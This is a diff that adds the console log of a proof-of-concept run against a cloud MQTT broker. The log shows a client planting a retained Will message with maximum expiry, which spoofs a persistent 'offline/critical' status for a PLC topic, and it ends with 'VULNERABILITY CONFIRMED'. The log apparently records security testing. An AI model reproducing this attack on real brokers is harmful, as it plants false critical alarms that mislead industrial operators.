@@ -1,0 +1,43 @@
+d:\MqttTest\mosquitto-master\cve\07-will-expiry-persistence\poc.py:68: DeprecationWarning: Callback API version 1 is deprecated, update to latest version
+  c = mqtt.Client(CBV1, client_id=client_id, protocol=mqtt.MQTTv5)
+
+======================================================================
+  PoC #13 ！ Will + Message Expiry Persistence
+======================================================================
+  [2026-03-28T15:06:04.660887Z] Target: <redacted>.s1.eu.hivemq.cloud:8883 (TLS=True)
+
+======================================================================
+  Test A: Will with Message Expiry = 0xFFFFFFFF (~136 years)
+======================================================================
+  [2026-03-28T15:06:10.295209Z] Subscriber listening on 'status/clients/plc-01'
+  [2026-03-28T15:06:12.367286Z] Attacker CONNECT: will_retain=1, will_expiry=4294967295
+  [2026-03-28T15:06:13.368100Z] Attacker disconnected (TCP kill, no DISCONNECT)
+  [2026-03-28T15:06:13.650752Z] Will received: payload='{"state": "offline", "severity": "critical", "reason": "cont...'
+  [2026-03-28T15:06:13.650787Z] Message Expiry Interval in PUBLISH: 4294967295
+  [2026-03-28T15:06:13.650798Z] [PASS] Will delivered with very long expiry (4294967295s 「 49710 days)
+
+======================================================================
+  Test B: New subscriber connects 5s later ！ retained Will?
+======================================================================
+  [2026-03-28T15:06:13.651462Z] Waiting 5 seconds...
+  [2026-03-28T15:06:20.522719Z] Retained Will received: payload='{"state": "offline", "severity": "critical", "reason": "cont...' retain=True
+  [2026-03-28T15:06:20.522760Z] Message Expiry Interval: 4294967295
+  [2026-03-28T15:06:20.522767Z] [PASS] Retained Will persists after 5 seconds (expiry=MAX)
+
+======================================================================
+  SUMMARY
+======================================================================
+  [2026-03-28T15:06:23.569450Z] Test A (Will with max expiry delivered):  PASS
+  [2026-03-28T15:06:23.569480Z] Test B (Retained Will persists after 5s): PASS
+  [2026-03-28T15:06:23.569486Z] 
+  [2026-03-28T15:06:23.569491Z] [VULNERABILITY CONFIRMED]
+  [2026-03-28T15:06:23.569495Z] 
+  [2026-03-28T15:06:23.569499Z] Attacker planted a retained Will with Message Expiry = 4294967295
+  [2026-03-28T15:06:23.569508Z] (136 years). The fake 'offline/critical' status:
+  [2026-03-28T15:06:23.569511Z]   - Was delivered to live subscribers immediately
+  [2026-03-28T15:06:23.569515Z]   - Persists as a retained message
+  [2026-03-28T15:06:23.569518Z]   - Has a near-infinite expiry ！ it will outlast the broker itself
+  [2026-03-28T15:06:23.569522Z]   - Can only be removed by explicit empty-retain publish
+  [2026-03-28T15:06:23.569525Z] 
+  [2026-03-28T15:06:23.569529Z] vs. legitimate offline notifications (typically expiry=60-300s):
+  [2026-03-28T15:06:23.569544Z]   - This attack creates PERMANENT false state
